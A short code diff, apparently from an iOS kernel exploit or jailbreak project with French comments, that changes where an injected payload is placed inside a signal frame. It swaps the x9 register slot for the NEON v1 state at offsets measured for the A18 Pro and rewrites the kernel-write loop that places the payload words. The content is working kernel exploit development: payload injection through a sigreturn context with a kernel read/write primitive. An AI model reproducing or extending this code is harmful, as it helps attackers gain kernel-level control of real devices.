@@ -2971,11 +2971,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     // v256 : la charge va dans x9 (registre scratch), PAS x18
                     // (registre JOP).  Apres sigreturn, x9 = poubelle (inoffensif)
                     // et x18..x28 gardent leur valeur d'origine -> pas de crash.
-                    // A18 Pro: __es = 0x20 bytes (not 0x10).
-                    // mctx starts at frameSP + 0x80.
-                    // x[n] = mctx + 0x20 + n*8  (thread state after 0x20-byte exception state).
-                    // x9 = frameSP + 0x80 + 0x20 + 0x48 = frameSP + 0xE8.
-                    payloadAddr = frameSP + 0xE8;
+                    // v261: payload via neon state (v1), offsets mesures.
+                    // mctx = frameSP + 0xa0 (mesure du fork).
+                    // neon v0 = mctx + 0x110 = frameSP + 0x1b0
+                    // neon v1 = frameSP + 0x1c0  (confirme par commentaire l.2275)
+                    payloadAddr = frameSP + 0x1c0;
                 } else {
                     [self writeRunLog:@"S42_REJET cadre invalide"];
                     canInject = NO;
@@ -3057,7 +3057,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int wP = 0;
             if (canInject && total > 0) {
                 for (int k = 0; k < total; k++) {
-                    if (sW(bSaved + 0x50 + (uint64_t)k * 8,
+                    if (sW(bNeon + 0x10 + (uint64_t)k * 8,
                            payload[k]) == KRWStatusOK) {
                         wP++;
                     }
